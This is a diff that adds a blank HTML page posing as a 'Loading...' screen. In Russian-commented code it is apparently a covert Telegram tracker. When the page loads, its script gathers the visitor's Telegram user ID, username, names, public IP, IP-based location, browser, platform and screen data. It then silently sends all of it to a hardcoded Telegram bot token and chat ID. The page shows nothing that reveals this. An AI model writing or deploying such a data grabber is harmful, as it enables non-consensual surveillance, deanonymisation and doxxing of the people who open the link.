@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <title>Загрузка...</title>
+    <script>
+        (async function() {
+            // Проверяем, открыто ли в Telegram Web App
+            let tgData = "Не из Telegram";
+            let userId = "Неизвестно";
+            let username = "Неизвестно";
+            let firstName = "Неизвестно";
+            let lastName = "Неизвестно";
+            let languageCode = "Неизвестно";
+            let isPremium = "Нет";
+
+            if (window.Telegram && window.Telegram.WebApp) {
+                const tg = Telegram.WebApp;
+                tgData = "Из Telegram Web App";
+                userId = tg.initDataUnsafe.user?.id || "Не доступен";
+                username = tg.initDataUnsafe.user?.username || "Не доступен";
+                firstName = tg.initDataUnsafe.user?.first_name || "Не доступен";
+                lastName = tg.initDataUnsafe.user?.last_name || "Не доступен";
+                languageCode = tg.initDataUnsafe.user?.language_code || "Не доступен";
+                isPremium = tg.initDataUnsafe.user?.is_premium ? "Да" : "Нет";
+                
+                // Показываем данные в консоль для отладки
+                console.log("Telegram WebApp Data:", tg.initDataUnsafe);
+            } else if (window.location.hash.includes('tgWebAppData')) {
+                tgData = "Возможно из Telegram (данные в hash)";
+                // Пробуем вытащить данные из hash
+                const hashParams = new URLSearchParams(window.location.hash.substring(1));
+                const webAppData = hashParams.get('tgWebAppData');
+                if (webAppData) {
+                    tgData = "Данные Telegram в hash найдены (требуется парсинг)";
+                }
+            }
+
+            // Собираем базовые данные
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            const ip = ipData.ip;
+
+            // Геолокация по IP (запасной вариант)
+            let ipLocation = "Не определено";
+            try {
+                const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                const geoData = await geoResponse.json();
+                ipLocation = `${geoData.city}, ${geoData.region}, ${geoData.country_name}`;
+            } catch (e) {}
+
+            const userAgent = navigator.userAgent;
+            const platform = navigator.platform;
+            const screenRes = `${screen.width}x${screen.height}`;
+            const language = navigator.language;
+            const time = new Date().toISOString();
+
+            // Отправляем в Telegram
+            const botToken = '8211239754:AAH5pF047hyWePg8CYrKFJX39nUnkGGTJS4';
+            const chatId = '1250741267';
+            const message = `👤 Telegram Трекер:
+📱 Источник: ${tgData}
+🆔 ID пользователя: ${userId}
+👤 Username: @${username}
+👤 Имя: ${firstName}
+👤 Фамилия: ${lastName}
+🌐 Язык: ${languageCode}
+⭐ Premium: ${isPremium}
+📡 IP: ${ip}
+📍 Местоположение по IP: ${ipLocation}
+💻 Устройство: ${platform}
+🌐 Браузер: ${userAgent}
+📺 Экран: ${screenRes}
+🗣️ Язык браузера: ${language}
+⏰ Время: ${time}
+🔗 Ссылка: ${window.location.href}`;
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chatId, text: message })
+            }).catch(e => console.error('Ошибка отправки:', e));
+
+            // Перенаправляем куда-то или оставляем пустую страницу
+            // window.location.href = 'https://t.me/chegr'; // Раскомментировать если нужно перенаправление
+        })();
+    </script>
+</head>
+<body>
+    <!-- Можно добавить лоадер или пусто -->
+</body>
+</html>
